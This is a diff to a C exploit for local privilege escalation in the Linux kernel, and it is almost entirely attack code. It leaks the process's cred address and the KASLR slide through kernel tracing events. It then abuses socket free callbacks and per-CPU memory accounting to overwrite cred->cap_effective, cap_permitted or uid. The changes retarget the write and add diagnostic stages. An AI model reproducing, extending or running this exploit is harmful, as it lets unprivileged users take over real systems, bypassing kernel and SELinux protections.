@@ -386,7 +386,7 @@ static void build_safe_skb_common(void)
  * per-CPU forward-allocation counter.  Only when that counter crosses
  * -sysctl_mem_pcpu_rsv (256 pages) does it clear the counter and add the
  * negative remainder to proto->memory_allocated with atomic_long.
- * Point per_cpu_fw_alloc at the real TCP per-CPU counter and charge
+ * Point per_cpu_fw_alloc at an idle per-CPU debug counter and charge
  * 65536 pages, so the counter must cross the reserve: the negative value
  * is added to target as a 64-bit atomic_long.  With target set to
  * cred->cap_effective this turns 0 into a mask with CAP_SYS_PTRACE set.
@@ -408,7 +408,7 @@ static void build_safe_rfree_write(unsigned long target)
 	pl_put_u32(soff + KP_OFF_SOCK_SK_FORWARD_ALLOC, 0U);
 	pl_put_u64(poff + KP_OFF_PROTO_MEMORY_ALLOCATED, target);
 	pl_put_u64(poff + KP_OFF_PROTO_PER_CPU_FW_ALLOC,
-		   KP_PERCPU_TCP_FW_ALLOC + g_slide);
+		   KP_PERCPU_KDE_REF_COUNT + g_slide);
 }
 
 /*
@@ -440,22 +440,33 @@ static int read_selinux_enforce(void)
 	return rc;
 }
 
-static int read_self_capeff(unsigned long long *out)
+static int read_self_cap_field(const char *prefix, unsigned long long *out)
 {
 	FILE *f = fopen("/proc/self/status", "r");
 	char line[512];
 	unsigned long long v = 0;
+	size_t plen = strlen(prefix);
 	if (!f)
 		return -1;
 	while (fgets(line, sizeof(line), f)) {
-		if (!strncmp(line, "CapEff:", 7)) {
-			(void)sscanf(line + 7, "%llx", &v);
+		if (!strncmp(line, prefix, plen)) {
+			(void)sscanf(line + plen, "%llx", &v);
 			break;
 		}
 	}
 	fclose(f);
 	*out = v;
 	return 0;
+}
+
+static int read_self_capeff(unsigned long long *out)
+{
+	return read_self_cap_field("CapEff:", out);
+}
+
+static int read_self_caprm(unsigned long long *out)
+{
+	return read_self_cap_field("CapPrm:", out);
 }
 
 static int tf_write(const char *path, const char *s)
@@ -932,10 +943,10 @@ static int trace_cred_and_slide(unsigned long *cred_out, unsigned long *slide_ou
 	force_rss_stat_event();
 	for (i = 0; i < 16; i++)
 		(void)tf_drain_cpu(i, g_trace_buf, 64U << 20);
-	for (i = 0; i < 8; i++)
-		(void)syscall(SYS_setuid, uid);
 	for (tries = 0; tries < 4 && !cred; tries++) {
 		size_t n, page;
+		(void)tf_drain_cpu(cpu, g_trace_buf, 64U << 20);
+		(void)syscall(SYS_setuid, uid);
 		usleep(20000);
 		n = tf_drain_cpu(cpu, g_trace_buf, 64U << 20);
 		for (page = 0; page + 4096 <= n; page += 4096) {
@@ -975,10 +986,8 @@ static int trace_cred_and_slide(unsigned long *cred_out, unsigned long *slide_ou
 				cs = (unsigned long)rcs;
 			}
 		}
-		if (!cred) {
-			(void)syscall(SYS_setuid, uid);
+		if (!cred)
 			continue;
-		}
 	}
 	(void)tf_write("/sys/kernel/tracing/events/kmem/rss_stat/trigger",
 		       "!enable_event:kmem:kmem_cache_alloc");
@@ -1541,7 +1550,7 @@ static int kernel_params_complete(void)
 	       KP_INIT_TASK != 0 && KP_PREPARE_CREDS != 0 &&
 	       KP_SOCK_RFREE_JT != 0 && KP_SOCK_WFREE_JT != 0 &&
 	       KP_CTL_ENTRY != 0 && KP_CTL_DATA != 0 &&
-	       KP_SELINUX_STATE != 0 && KP_PERCPU_TCP_FW_ALLOC != 0 &&
+	       KP_SELINUX_STATE != 0 && KP_PERCPU_KDE_REF_COUNT != 0 &&
 	       KP_ANCHOR_M_NEXT_CJT != 0 &&
 	       KP_ANCHOR_CS_START_CJT != 0 &&
 	       KP_ANCHOR_BIT_WAIT_E80 != 0 &&
@@ -1957,7 +1966,8 @@ int main(int argc, char **argv)
 			unsigned long selinux = KP_SELINUX_STATE + slide;
 			unsigned long long capv = 0;
 			int npages = 0, full_pages = 0, mapped = 0, p, q, kk, w;
-			int cap_tries = 0, selinux_ok = 0;
+			int cap_tries = 0, selinux_ok = 0, diag_stage = 0, cap_mode = 0;
+			unsigned int orig_uid = (unsigned int)getuid();
 			if (!g_cred) {
 				fprintf(stderr, "[SAFE] no cred\n");
 				fflush(stderr);
@@ -2074,8 +2084,17 @@ int main(int argc, char **argv)
 					}
 					Q = pages[pg_i].page;
 					g_B = Q;
-					build_safe_rfree_write(g_cred +
-							       KP_OFF_CRED_CAP_EFF);
+					cap_mode = diag_stage == 1 ? 1 :
+						   (diag_stage == 2 ? 2 : 0);
+					if (cap_mode == 1)
+						build_safe_rfree_write(g_cred +
+								       KP_OFF_CRED_CAP_PRM);
+					else if (cap_mode == 2)
+						build_safe_wfree_write(g_cred +
+								       KP_OFF_CRED_UID);
+					else
+						build_safe_rfree_write(g_cred +
+								       KP_OFF_CRED_CAP_EFF);
 					oracle_discard();
 					sent = uds_send_all(g_pl);
 					oracle_collect_for_spray();
@@ -2105,7 +2124,8 @@ int main(int argc, char **argv)
 							continue;
 						ch[gi][kk] = -1;
 						closed_kk++;
-						cap_tries++;
+						if (cap_mode == 0)
+							cap_tries++;
 						close_via_thread(fd, 0);
 						for (w = 0; w < 5; w++) {
 							usleep(20000);
@@ -2121,6 +2141,24 @@ int main(int argc, char **argv)
 					fflush(stderr);
 					if (capv)
 						break;
+					if (cap_mode == 1) {
+						unsigned long long prmv = 0;
+						diag_stage = 2;
+						if (read_self_caprm(&prmv) == 0)
+							fprintf(stderr, "[D] cap_prm=%llx\n", prmv);
+						fflush(stderr);
+						continue;
+					}
+					if (cap_mode == 2) {
+						diag_stage = 3;
+						fprintf(stderr,
+							"[D] uid_after_wfree=%d orig=%u\n",
+							getuid(), orig_uid);
+						fflush(stderr);
+						continue;
+					}
+					if (diag_stage == 0)
+						diag_stage = 1;
 				}
 				fprintf(stderr,
 					"[SAFE] cap_eff=%llx after %d attempts, verified=%d resprays=%d (uid=%d)\n",
